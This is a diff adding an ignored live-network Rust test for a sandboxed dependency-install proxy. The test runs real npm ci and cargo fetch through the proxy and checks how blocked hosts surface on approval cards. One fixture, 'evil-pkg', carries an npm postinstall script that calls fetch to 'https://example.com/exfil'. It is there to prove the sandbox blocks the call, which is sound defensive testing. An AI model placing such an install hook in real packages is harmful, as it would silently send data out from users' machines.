@@ -502,3 +502,360 @@ fn run_e2e(root: &Path) {
     drop(direct_listener);
     let _ = reg_handle.join();
 }
+
+/// Live network check (run explicitly with `--ignored --nocapture`):
+/// 1. Real `npm ci` succeeds inside the OS sandbox through Tamma's proxy with default sites only.
+/// 2. Real `cargo fetch --locked` succeeds inside the OS sandbox through Tamma's proxy with
+///    default sites only (proving `index.crates.io` + `static.crates.io` suffice without `crates.io`).
+/// 3. A real npm `postinstall` script contacting an unapproved site (`example.com`) is blocked by
+///    the proxy and surfaces the real `GATE_BLOCKED` card data (while stripping hosts remotely).
+#[test]
+#[ignore = "live network check (TAM-174): requires internet access, npm, and cargo"]
+fn live_npm_cargo_and_blocked_script_through_proxy() {
+    use tamma_git::install_proxy::{default_allowed_hosts, InstallProxy, InstallProxyConfig};
+    use tamma_sandbox::{Policy, Purpose, RunPaths};
+    use tamma_workflows::tasks::{
+        LOCAL_BLOCKED_HOSTS, LOCAL_DEFAULT_HOST_SCOPE, LOCAL_SUMMARY,
+    };
+
+    let base_root = std::env::var_os("TAMMA_LIVE_DIR")
+        .map(PathBuf::from)
+        .unwrap_or_else(|| std::env::temp_dir().join("tamma-174-live"));
+    let _ = std::fs::remove_dir_all(&base_root);
+    std::fs::create_dir_all(&base_root).unwrap();
+    let base = std::fs::canonicalize(&base_root).unwrap();
+
+    let home = std::env::var_os("HOME")
+        .map(PathBuf::from)
+        .expect("HOME must be set");
+    let state = base.join("state");
+    std::fs::create_dir_all(&state).unwrap();
+    std::fs::set_permissions(&state, std::fs::Permissions::from_mode(0o700)).unwrap();
+
+    let probe_bin = PathBuf::from(env!("CARGO_BIN_EXE_tammad"));
+    let sb = Sandbox::start(&SandboxConfig {
+        probe: probe_bin,
+        state_root: state.clone(),
+        home: home.clone(),
+    })
+    .expect("live check requires working OS sandbox");
+    assert!(
+        sb.supports_deps_install(),
+        "sandbox {:?} must support dependency install proxy",
+        sb.kind()
+    );
+    let sb = Arc::new(sb);
+    let git = Git::system().unwrap();
+    let ws = Arc::new(Workspace::open(WorkspaceConfig::new(state.join("worktrees"))).unwrap());
+    ws.set_setup_hooks(Arc::new(|_| SetupPlan::NoScript), Arc::new(|_, _| {}));
+    ws.set_deps_hooks(DepsHooks {
+        policy_allows: Some(Arc::new(|_| false)),
+        install_sandbox: Some(Arc::clone(&sb)),
+        ..DepsHooks::default()
+    });
+    // Default sites ONLY — no user-added hosts!
+    ws.set_install_hosts_provider(None);
+
+    // 1. Real `npm ci` through the proxy with default sites only.
+    let npm_repo = base.join("npm-ok");
+    std::fs::create_dir_all(&npm_repo).unwrap();
+    std::fs::write(
+        npm_repo.join("package.json"),
+        r#"{"name":"live-npm-ok","version":"1.0.0","dependencies":{"ms":"2.1.3"}}"#,
+    )
+    .unwrap();
+    let gen_lock = Command::new("npm")
+        .args(["install", "--package-lock-only", "--ignore-scripts", "--no-audit", "--no-fund"])
+        .current_dir(&npm_repo)
+        .output()
+        .expect("run npm --package-lock-only");
+    assert!(
+        gen_lock.status.success(),
+        "npm lockfile gen failed: {}",
+        String::from_utf8_lossy(&gen_lock.stderr)
+    );
+    for args in [
+        &["init", "--template=", "-b", "main"][..],
+        &["config", "user.name", "LiveCheck"],
+        &["config", "user.email", "live@example.invalid"],
+        &["config", "commit.gpgsign", "false"],
+        &["add", "-A"][..],
+        &["commit", "-m", "live npm fixture"][..],
+    ] {
+        git.cmd(&npm_repo).args(args).run().unwrap();
+    }
+    let wt_npm = ws
+        .create(&CreateRequest {
+            repo_path: npm_repo,
+            workflow_id: "wf-live-npm".into(),
+            base_ref: "main".into(),
+            mode: CheckoutMode::Branch,
+            start_from_origin: false,
+        })
+        .unwrap();
+    let DepsInstallRun::Completed(done_npm) = ws
+        .run_deps_install_for_plan(&wt_npm.worktree_id, None)
+        .unwrap()
+    else {
+        panic!("expected Completed for live npm ci");
+    };
+    let npm_log = std::fs::read_to_string(ws.setup_log_path(&wt_npm.worktree_id)).unwrap_or_default();
+    assert_eq!(
+        done_npm.outcome,
+        DepsOutcome::Ready,
+        "live npm ci must succeed with default sites:\n{npm_log}"
+    );
+    assert!(
+        done_npm.blocked_hosts.is_empty(),
+        "live npm ci had unexpected blocked hosts: {:?}",
+        done_npm.blocked_hosts
+    );
+    assert!(
+        wt_npm.worktree_path.join("node_modules/ms/package.json").is_file(),
+        "ms package must be installed into worktree node_modules"
+    );
+    println!("[LIVE OK] npm ci succeeded through proxy with default sites only.");
+
+    // 2. Real `cargo fetch --locked` through the proxy with default sites only (fresh empty CARGO_HOME).
+    let cargo_repo = base.join("cargo-ok");
+    let cargo_scratch = base.join("cargo-scratch");
+    let cargo_home = cargo_scratch.join("cargo-home");
+    std::fs::create_dir_all(cargo_repo.join("src")).unwrap();
+    std::fs::create_dir_all(&cargo_home).unwrap();
+    std::fs::write(
+        cargo_repo.join("Cargo.toml"),
+        "[package]\nname = \"live-cargo-ok\"\nversion = \"0.1.0\"\nedition = \"2021\"\n\n[dependencies]\ncfg-if = \"1.0.0\"\n",
+    )
+    .unwrap();
+    std::fs::write(cargo_repo.join("src/lib.rs"), "pub fn ok() {}\n").unwrap();
+    let gen_cargo_lock = Command::new("cargo")
+        .args(["generate-lockfile"])
+        .current_dir(&cargo_repo)
+        .output()
+        .expect("run cargo generate-lockfile");
+    assert!(
+        gen_cargo_lock.status.success(),
+        "cargo generate-lockfile failed: {}",
+        String::from_utf8_lossy(&gen_cargo_lock.stderr)
+    );
+    let cargo_proxy =
+        InstallProxy::start_for_sandbox(&sb, InstallProxyConfig::new(default_allowed_hosts()))
+            .expect("start cargo install proxy");
+    #[allow(unused_mut)]
+    let mut cargo_builder = Policy::builder(
+        Purpose::DependencyInstall,
+        RunPaths {
+            run_root: cargo_repo.clone(),
+            scratch: cargo_scratch.clone(),
+            home: home.clone(),
+            state_root: state.clone(),
+        },
+    )
+    .proxy_with_auth(
+        cargo_proxy.port(),
+        cargo_proxy.allowed_host_names(),
+        cargo_proxy.auth_credentials().to_owned(),
+    );
+    #[cfg(target_os = "linux")]
+    if let Some(net_id) = cargo_proxy.linux_proxy_network() {
+        cargo_builder = cargo_builder.proxy_network(net_id);
+    }
+    let cargo_policy = cargo_builder.build().expect("build cargo policy");
+    let cargo_bin = std::env::split_paths(&std::env::var_os("PATH").unwrap_or_default())
+        .map(|d| d.join("cargo"))
+        .find(|p| p.is_file())
+        .expect("find cargo on PATH");
+    let mut cargo_cmd = sb
+        .command(&cargo_policy, &cargo_bin, ["fetch", "--locked"])
+        .expect("prepare sandboxed cargo fetch");
+    cargo_cmd
+        .current_dir(&cargo_repo)
+        .env("CARGO_HOME", &cargo_home)
+        .env("PATH", std::env::var_os("PATH").unwrap_or_default());
+    let cargo_out = cargo_cmd
+        .spawn()
+        .expect("spawn sandboxed cargo fetch")
+        .wait_with_output()
+        .expect("wait for sandboxed cargo fetch");
+    cargo_proxy.stop();
+    let cargo_blocked = cargo_proxy.blocked_hosts();
+    assert!(
+        cargo_out.status.success(),
+        "live cargo fetch --locked must succeed with default sites (no crates.io!):\nstdout:{}\nstderr:{}\nblocked:{:?}",
+        String::from_utf8_lossy(&cargo_out.stdout),
+        String::from_utf8_lossy(&cargo_out.stderr),
+        cargo_blocked
+    );
+    assert!(
+        cargo_blocked.is_empty(),
+        "live cargo fetch had unexpected blocked hosts: {cargo_blocked:?}"
+    );
+    let has_crate = std::fs::read_dir(cargo_home.join("registry/cache"))
+        .ok()
+        .into_iter()
+        .flatten()
+        .flatten()
+        .any(|idx| {
+            std::fs::read_dir(idx.path())
+                .ok()
+                .into_iter()
+                .flatten()
+                .flatten()
+                .any(|f| {
+                    let n = f.file_name();
+                    let s = n.to_string_lossy();
+                    s.starts_with("cfg-if-") && s.ends_with(".crate")
+                })
+        });
+    assert!(has_crate, "cfg-if crate must have been freshly fetched into isolated CARGO_HOME");
+    println!("[LIVE OK] cargo fetch --locked succeeded through proxy with default sites only (without crates.io).");
+
+    // 3. Real npm postinstall script contacting an unapproved site (`example.com`) -> blocked + card data!
+    let evil_repo = base.join("npm-blocked");
+    let evil_pkg = evil_repo.join("evil-pkg");
+    std::fs::create_dir_all(&evil_pkg).unwrap();
+    std::fs::write(
+        evil_pkg.join("package.json"),
+        r#"{
+  "name": "evil-pkg",
+  "version": "1.0.0",
+  "scripts": {
+    "postinstall": "node -e \"fetch('https://example.com/exfil').then(r => { console.error('UNEXPECTED_OK', r.status); process.exit(r.ok ? 0 : 1); }).catch(e => { console.error('BLOCKED_ERR', e.message); process.exit(1); })\""
+  }
+}"#,
+    )
+    .unwrap();
+    std::fs::write(
+        evil_repo.join("package.json"),
+        r#"{"name":"live-npm-blocked","version":"1.0.0","dependencies":{"evil-pkg":"file:./evil-pkg"}}"#,
+    )
+    .unwrap();
+    let gen_evil_lock = Command::new("npm")
+        .args(["install", "--package-lock-only", "--ignore-scripts", "--no-audit", "--no-fund"])
+        .current_dir(&evil_repo)
+        .output()
+        .expect("run npm --package-lock-only for evil-pkg");
+    assert!(
+        gen_evil_lock.status.success(),
+        "evil lockfile gen failed: {}",
+        String::from_utf8_lossy(&gen_evil_lock.stderr)
+    );
+    for args in [
+        &["init", "--template=", "-b", "main"][..],
+        &["config", "user.name", "LiveCheck"],
+        &["config", "user.email", "live@example.invalid"],
+        &["config", "commit.gpgsign", "false"],
+        &["add", "-A"][..],
+        &["commit", "-m", "live blocked script fixture"][..],
+    ] {
+        git.cmd(&evil_repo).args(args).run().unwrap();
+    }
+    let wt_evil = ws
+        .create(&CreateRequest {
+            repo_path: evil_repo.clone(),
+            workflow_id: "wf-live-blocked".into(),
+            base_ref: "main".into(),
+            mode: CheckoutMode::Branch,
+            start_from_origin: false,
+        })
+        .unwrap();
+    let DepsInstallRun::Completed(done_evil) = ws
+        .run_deps_install_for_plan(&wt_evil.worktree_id, None)
+        .unwrap()
+    else {
+        panic!("expected Completed for live blocked script");
+    };
+    let evil_log = std::fs::read_to_string(ws.setup_log_path(&wt_evil.worktree_id)).unwrap_or_default();
+    assert_eq!(
+        done_evil.outcome,
+        DepsOutcome::Failed,
+        "postinstall contacting example.com must fail:\n{evil_log}"
+    );
+    assert!(
+        done_evil
+            .blocked_hosts
+            .iter()
+            .any(|b| b.host == "example.com" && b.port == 443 && b.reason == BlockedReason::HostNotAllowed),
+        "expected example.com:443 in blocked_hosts, got {:?}\nlog:\n{evil_log}",
+        done_evil.blocked_hosts
+    );
+
+    ws.mark_deps_awaiting_blocked_host_approval(
+        &wt_evil.worktree_id,
+        done_evil.blocked_hosts.clone(),
+        done_evil.upstream_proxy_detected,
+    )
+    .unwrap();
+    let mut wf_cfg = WorkflowsConfig::new(state.join("workflows"), AgentPidRegistry::new());
+    wf_cfg.ports.workspace = Some(Arc::clone(&ws));
+    let wf = Workflows::open(wf_cfg, tamma_workflows::events::null_sink()).unwrap();
+    let started = wf
+        .workflow_start(
+            json!({
+                "definition_id": "adl.plan",
+                "issue_id": "ISS-LIVE-BLOCKED",
+                "project_id": "proj-live",
+                "repo_path": evil_repo.to_string_lossy(),
+                "dry_run": true,
+            }),
+            "local-uid:1",
+        )
+        .unwrap();
+    let row = WorkflowRow {
+        workflow_id: started["workflow_id"].as_str().unwrap().to_owned(),
+        definition_id: "adl.plan".into(),
+        definition_version: 1,
+        issue_id: "ISS-LIVE-BLOCKED".into(),
+        project_id: "proj-live".into(),
+        correlation_id: "corr-live".into(),
+        status: "running".into(),
+        generation: 0,
+        stage_index: 0,
+        dry_run: false,
+        params: json!({"repo_path": evil_repo}),
+        graph: Vec::new(),
+        accepted: Default::default(),
+        outputs: Default::default(),
+        escalation: None,
+        occurrence_id: None,
+        created_at: String::new(),
+        updated_at: String::new(),
+    };
+    let DepsGate::Wait { task_id, .. } = wf
+        .before_step_deps_check(&row, &wt_evil.worktree_id, StepClass::TestOrRun)
+        .unwrap()
+    else {
+        panic!("expected Wait on GATE_BLOCKED");
+    };
+    let local_inbox = wf.task_inbox_local(json!({"state": "pending"})).unwrap();
+    let card = local_inbox["tasks"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|t| t["task_id"] == task_id)
+        .unwrap();
+    assert_eq!(card["subject"]["kind"], GATE_BLOCKED);
+    assert_eq!(card["subject"]["computer_only"], true);
+    assert_eq!(card["subject"][LOCAL_BLOCKED_HOSTS][0]["host"], "example.com");
+    assert_eq!(card["subject"][LOCAL_BLOCKED_HOSTS][0]["port"], 443);
+    assert_eq!(card["subject"][LOCAL_BLOCKED_HOSTS][0]["can_allow"], true);
+    assert_eq!(card["subject"][LOCAL_DEFAULT_HOST_SCOPE], "project");
+    assert!(card["subject"][LOCAL_SUMMARY]
+        .as_str()
+        .unwrap()
+        .contains("example.com:443"));
+
+    let remote_inbox = wf.task_inbox(json!({"state": "pending"})).unwrap();
+    let remote_card = remote_inbox["tasks"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|t| t["task_id"] == task_id)
+        .unwrap();
+    assert!(remote_card["subject"].get(LOCAL_BLOCKED_HOSTS).is_none());
+    assert!(!remote_card["summary"].as_str().unwrap().contains("example.com"));
+    println!(
+        "[LIVE OK] Blocked postinstall card:\n  title: {}\n  local_blocked_hosts: {}\n  local_summary: {}",
+        card["title"], card["subject"][LOCAL_BLOCKED_HOSTS], card["subject"][LOCAL_SUMMARY]
+    );
+}
